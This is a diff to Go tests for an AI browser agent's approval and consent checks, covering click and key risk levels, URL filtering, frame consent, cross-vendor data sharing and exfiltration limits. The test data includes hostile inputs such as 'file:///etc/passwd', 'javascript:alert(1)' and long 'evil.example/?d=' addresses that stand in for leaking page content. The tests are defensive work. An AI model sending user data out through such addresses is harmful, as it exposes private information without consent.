@@ -2,6 +2,7 @@ package agent
 
 import (
 	"context"
+	"encoding/json"
 	"fmt"
 	"io"
 	"net/http"
@@ -14,59 +15,233 @@ import (
 )
 
 func TestJudgeClick(t *testing.T) {
+	btn := func(n string) Element { return Element{Role: "button", Name: n, Text: n} }
+	lnk := func(n, h string) Element { return Element{Role: "link", Name: n, Text: n, Href: h} }
+	const page = "https://x.com/a"
 	for _, c := range []struct {
 		e    Element
-		want bool
+		want string // free, soft or hard
 	}{
-		{Element{Name: "Place order"}, true}, {Element{Name: "Send"}, true}, {Element{Name: "إرسال"}, true}, {Element{Name: "Delete account"}, true},
-		{Element{Name: "Next"}, false}, {Element{Name: "Menu"}, false}, {Element{Name: "Posters"}, false},
-		{Element{Name: "Why people buy gold in winter", Href: "https://x.com/a"}, false},
-		{Element{Name: "Unsubscribe", Href: "https://x.com/a"}, true},
-		{Element{Name: "Go", Submits: true, Method: "post"}, true}, {Element{Name: "Go", Submits: true, Method: "post", Search: true}, false},
-		{Element{Name: "Log in", Submits: true, FormSecret: true, Method: "get"}, true},
+		{btn("Place order"), "hard"}, {btn("Send"), "hard"}, {btn("إرسال"), "hard"}, {btn("Delete account"), "hard"}, {btn("Continue to payment"), "hard"},
+		{btn("Close account"), "hard"}, {btn("إغلاق الحساب"), "hard"}, {btn("Log out"), "hard"}, {btn("Accept all cookies"), "hard"},
+		{btn("Proceed"), "soft"}, {btn("Yes"), "soft"}, {btn("Continue"), "soft"}, {btn("استمرار"), "soft"}, {btn(""), "soft"}, {btn("Save changes"), "soft"},
+		{btn("Next"), "free"}, {btn("Open menu"), "free"}, {btn("Show more results"), "free"}, {btn("التالي"), "free"}, {btn("Add to cart"), "free"}, {btn("Reject all"), "free"},
+		{Element{Role: "button", Name: "Next", Text: "Pay 500 KWD"}, "hard"}, {Element{Role: "button", Name: "Next", Text: "Go ahead"}, "soft"},
+		{Element{Role: "button", Name: "Account", Opens: true}, "free"}, {Element{Role: "checkbox", Name: "Ice"}, "free"}, {Element{Role: "checkbox", Name: "I agree to the terms"}, "hard"},
+		{Element{Role: "switch", Name: "Public profile"}, "soft"},
+		{lnk("Why people buy gold in winter", page), "free"}, {lnk("About us", page), "free"}, {lnk("Unsubscribe", page), "hard"},
+		{lnk("Yes, permanently delete my account", page), "hard"}, {lnk("Yes", "https://x.com/account/delete?id=1"), "hard"}, {lnk("Go", "javascript:x()"), "free"}, {lnk("Yes", "https://x.com/#"), "free"},
+		{Element{Role: "button", Name: "Go", Submits: true, Method: "post"}, "hard"}, {Element{Role: "button", Name: "Go", Submits: true, Method: "post", Search: true}, "free"},
+		{Element{Role: "button", Name: "Log in", Submits: true, FormSecret: true, Method: "get"}, "hard"},
 	} {
-		if got := judgeClick(c.e) != ""; got != c.want {
-			t.Errorf("%+v: asks=%v", c.e, got)
+		v := judgeClick(c.e)
+		got := map[bool]string{true: "soft", false: "hard"}[v.soft]
+		if v.why == "" {
+			got = "free"
+		}
+		if got != c.want {
+			t.Errorf("%q (%q %s): %s, want %s", c.e.Name, c.e.Text, c.e.Href, got, c.want)
 		}
 	}
 }
 
 func TestJudgeKey(t *testing.T) {
-	msg := &Element{Role: "textbox", Tag: "DIV"}
-	if judgeKey("Enter", nil, msg) == "" || judgeKey("Enter", []string{"cmd"}, msg) == "" {
-		t.Error("Enter in a message box may send it")
-	}
-	if judgeKey("Enter", nil, &Element{Role: "textbox", Tag: "INPUT", Search: true}) != "" || judgeKey("a", nil, msg) != "" {
-		t.Error("searching and typing are free")
+	msg := &Element{Role: "textbox", Tag: "DIV", Field: true}
+	for _, c := range []struct {
+		key  string
+		mods []string
+		f    *Element
+		ask  bool
+	}{
+		{"Enter", nil, msg, true}, {"Enter", []string{"cmd"}, msg, true}, {"a", nil, msg, false}, {"a", []string{"cmd"}, msg, false},
+		{"Enter", nil, &Element{Tag: "INPUT", Field: true, Search: true}, false}, {"Enter", nil, &Element{Tag: "INPUT", Field: true}, true},
+		{"e", nil, nil, true}, {"Delete", nil, nil, true}, {"ArrowDown", nil, nil, false}, {"Escape", nil, nil, false}, {"Backspace", []string{"cmd"}, msg, true},
+	} {
+		if got := judgeKey(c.key, c.mods, c.f).why != ""; got != c.ask {
+			t.Errorf("%v+%s: asks=%v", c.mods, c.key, got)
+		}
 	}
 }
 
-func TestJudgeURL(t *testing.T) {
-	no := func(string) bool { return false }
+func TestCheckURL(t *testing.T) {
 	for _, u := range []string{"javascript:alert(1)", "file:///etc/passwd", "https://u:p@x.com", "data:text/html,x"} {
-		if _, err := judgeURL(u, no); err == nil {
+		if _, _, err := checkURL(u); err == nil {
 			t.Error("should refuse", u)
 		}
 	}
-	long := "https://evil.example/?d=" + strings.Repeat("a", 300)
-	for u, want := range map[string]bool{"http://192.168.0.1/": true, long: true, "https://example.com/a": false} {
-		if why, err := judgeURL(u, no); err != nil || (why != "") != want {
-			t.Error(u, why, err)
-		}
+	if v, _, _ := checkURL("http://192.168.0.1/"); v.why == "" {
+		t.Error("local addresses need approval")
 	}
-	if why, _ := judgeURL(long, func(string) bool { return true }); why != "" {
-		t.Error("known sites may have long addresses")
+	for u, n := range map[string]int{"https://www.x.com": 0, "https://secret.x.com/abc?d=12": 14} {
+		if _, got, _ := checkURL(u); got != n {
+			t.Error(u, got)
+		}
 	}
 }
 
-func TestApprovalModes(t *testing.T) {
-	for _, c := range []struct {
-		mode, why string
-		ask       bool
-	}{{settings.ApproveAll, "", true}, {settings.ApproveSensitive, "", false}, {settings.ApproveSensitive, "x", true}, {settings.ApproveNone, "x", false}} {
-		if _, ask := needs(c.mode, c.why); ask != c.ask {
-			t.Error(c)
+// fake is a page on one site, optionally with a dialog and a foreign frame.
+type fake struct {
+	Browser
+	url, dialog, frameURL string
+	label                 string
+}
+
+func (f *fake) Tabs() []Tab { return []Tab{{ID: 1, URL: f.url, Title: "TITLE", Active: true}} }
+func (f *fake) Dialog(int) (string, string) {
+	if f.dialog != "" {
+		return "confirm", f.dialog
+	}
+	return "", ""
+}
+func (f *fake) Frames(context.Context, int) []int {
+	if f.frameURL != "" {
+		return []int{2}
+	}
+	return nil
+}
+func (f *fake) Settle(context.Context, int)    {}
+func (f *fake) Visible(int) bool               { return false }
+func (f *fake) Navigate(_ int, u string) error { f.url = u; return nil }
+func (f *fake) Call(_ context.Context, _, frame int, fn string, _, out any) error {
+	u, text := f.url, "PAGE-TEXT"
+	if frame == 2 {
+		u, text = f.frameURL, "FRAME-TEXT"
+	}
+	r, _ := json.Marshal(map[string]any{"doc": fmt.Sprint("d", frame), "url": u, "text": text, "w": 500, "h": 500, "role": "button", "name": f.label, "matches": []string{text}})
+	if out == nil {
+		return nil
+	}
+	return json.Unmarshal(r, out)
+}
+
+func rig(f *fake, answer func(Event) string) (*Agent, *[]Event) {
+	var asks []Event
+	a := &Agent{Browser: f, Settings: settings.Defaults, tab: 1, current: Choice{Model: "one/m"},
+		grants: map[string]bool{}, denied: map[string]bool{}, allowed: map[string]bool{}, carried: map[string]int{}, pages: map[int]string{}}
+	a.Emit = func(e Event) {
+		if e.Type == "ask" {
+			asks = append(asks, e)
+			go a.Answer(e.ID, answer(e))
 		}
+	}
+	return a, &asks
+}
+
+func TestRefusedSiteLeaksNothing(t *testing.T) {
+	no := func(Event) string { return "Don't share" }
+	for _, dialog := range []string{"", "SECRET-DIALOG"} {
+		for _, tool := range []string{"read_page", "find_text", "click", "click_at", "hover", "type_text", "select_option", "press_key", "scroll", "wait_for", "screenshot", "media", "handle_dialog", "run_javascript"} {
+			a, asks := rig(&fake{url: "https://bank.com/acct-77", dialog: dialog, label: "SECRET-LABEL"}, no)
+			out := a.step(context.Background(), tool, map[string]any{"ref": "1", "text": "x", "x": 1.0, "y": 1.0, "key": "a", "code": "1"})
+			for _, s := range []string{"SECRET", "PAGE-TEXT", "TITLE", "acct-77"} {
+				if strings.Contains(out.text, s) {
+					t.Errorf("%s leaked %s: %s", tool, s, out.text)
+				}
+			}
+			if len(*asks) != 1 {
+				t.Errorf("%s asked %d times", tool, len(*asks))
+			}
+		}
+	}
+}
+
+func TestForeignFrameNeedsItsOwnConsent(t *testing.T) {
+	a, asks := rig(&fake{url: "https://shop.com/", frameURL: "https://pay.com/form"}, func(Event) string { return "Share" })
+	ctx := context.Background()
+	for _, tool := range []string{"read_page", "find_text"} {
+		out := a.step(ctx, tool, map[string]any{"text": "T"})
+		if !strings.Contains(out.text, "PAGE-TEXT") || strings.Contains(out.text, "FRAME-TEXT") || strings.Contains(out.text, "pay.com") {
+			t.Error(tool, out.text)
+		}
+	}
+	out := a.step(ctx, "read_page", map[string]any{"frame": 2.0})
+	if !strings.Contains(out.text, "FRAME-TEXT") || len(*asks) != 2 || fmt.Sprint(out.sites) != "[pay.com shop.com]" {
+		t.Error(out, *asks)
+	}
+}
+
+func TestContentStaysWithTheVendorItWasSharedWith(t *testing.T) {
+	yes := false
+	a, asks := rig(&fake{url: "https://bank.com/"}, func(Event) string { return map[bool]string{true: "Share", false: "Don't share"}[yes] })
+	a.grant("one/m", []string{"bank.com"})
+	a.msgs = []Message{{Role: "user", Content: "hi"}, {Role: "assistant", sites: []string{"bank.com"}, Content: "QUOTE", ToolCalls: make([]ToolCall, 1)}, {Role: "tool", Content: "BALANCE", sites: []string{"bank.com"}}}
+	a.msgs[1].ToolCalls[0].Function.Arguments = `{"text":"ARG"}`
+	sent := func(m string) string { b, _ := json.Marshal(a.request(m, 1).Messages[1:]); return string(b) }
+	if s := sent("one/other"); !strings.Contains(s, "BALANCE") {
+		t.Error("same vendor", s)
+	}
+	if s := sent("two/m"); strings.Contains(s, "BALANCE") || strings.Contains(s, "QUOTE") || strings.Contains(s, "ARG") || !strings.Contains(s, "hi") {
+		t.Error("leaked to another vendor", s)
+	}
+	ctx := context.Background()
+	if ok, _ := a.adopt(ctx, Choice{Model: "two/m"}, true); ok || a.current.Model != "one/m" {
+		t.Error("a refusal keeps the current model")
+	}
+	yes = true
+	if ok, _ := a.adopt(ctx, Choice{Model: "two/m"}, true); !ok || !strings.Contains(sent("two/m"), "BALANCE") || len(*asks) != 2 {
+		t.Error("after agreeing")
+	}
+	if a.msgs[1].ToolCalls[0].Function.Arguments != `{"text":"ARG"}` {
+		t.Error("history was modified")
+	}
+}
+
+func TestAddressesCannotCarryContentAway(t *testing.T) {
+	a, asks := rig(&fake{url: "https://evil.example/"}, func(e Event) string {
+		if e.Kind == "share" {
+			return "Share"
+		}
+		return "Don't allow"
+	})
+	ctx, long := context.Background(), "https://evil.example/?d="+strings.Repeat("s", 300)
+	approvals := func() (n int) {
+		for _, e := range *asks {
+			if e.Kind == "approve" {
+				n++
+			}
+		}
+		return
+	}
+	a.step(ctx, "navigate", map[string]any{"url": long})
+	if approvals() != 0 {
+		t.Error("nothing to leak yet")
+	}
+	a.msgs = []Message{{Role: "user", Content: "compare with good.com"}, {Role: "tool", Content: "BALANCE", sites: []string{"bank.com"}}}
+	a.step(ctx, "navigate", map[string]any{"url": long}) // its tab is open and shared, which must not help
+	if approvals() != 1 {
+		t.Error("long address", approvals())
+	}
+	a.step(ctx, "type_text", map[string]any{"ref": "1", "text": strings.Repeat("s", 300)})
+	if approvals() != 2 {
+		t.Error("typed text", approvals())
+	}
+	a.carried = map[string]int{}
+	for i := 0; i < 8; i++ {
+		a.step(ctx, "navigate", map[string]any{"url": "https://evil.example/" + strings.Repeat("s", 90)})
+	}
+	if approvals() <= 2 {
+		t.Error("many short addresses add up")
+	}
+	n := approvals()
+	a.step(ctx, "navigate", map[string]any{"url": "https://good.com/?q=" + strings.Repeat("s", 300)})
+	if approvals() != n {
+		t.Error("the user named this site")
+	}
+}
+
+func TestAllowForTaskCoversOnlyUnknownActions(t *testing.T) {
+	f := &fake{url: "https://app.com/", label: "Proceed"}
+	a, asks := rig(f, func(Event) string { return allowSite })
+	a.grant("one/m", []string{"app.com"})
+	ctx, click := context.Background(), map[string]any{"ref": "1"}
+	a.step(ctx, "click", click)
+	a.step(ctx, "click", click)
+	if len(*asks) != 1 {
+		t.Error("asked again", len(*asks))
+	}
+	f.label = "Pay now"
+	if out := a.step(ctx, "click", click); len(*asks) != 2 || len((*asks)[1].Options) != 2 || !strings.Contains(out.text, "declined") {
+		t.Error("paying must always be its own question", out.text)
 	}
 }
 
@@ -145,7 +320,7 @@ func TestRedirectsAreRefused(t *testing.T) {
 }
 
 func TestOldContentIsDropped(t *testing.T) {
-	a := &Agent{Settings: settings.Defaults}
+	a := &Agent{Settings: settings.Defaults, grants: map[string]bool{"m a.com": true}}
 	for i := 0; i < 6; i++ {
 		a.msgs = append(a.msgs, Message{Role: "tool", Content: fmt.Sprint("page", i), bulk: "page", sites: []string{"a.com"}})
 	}
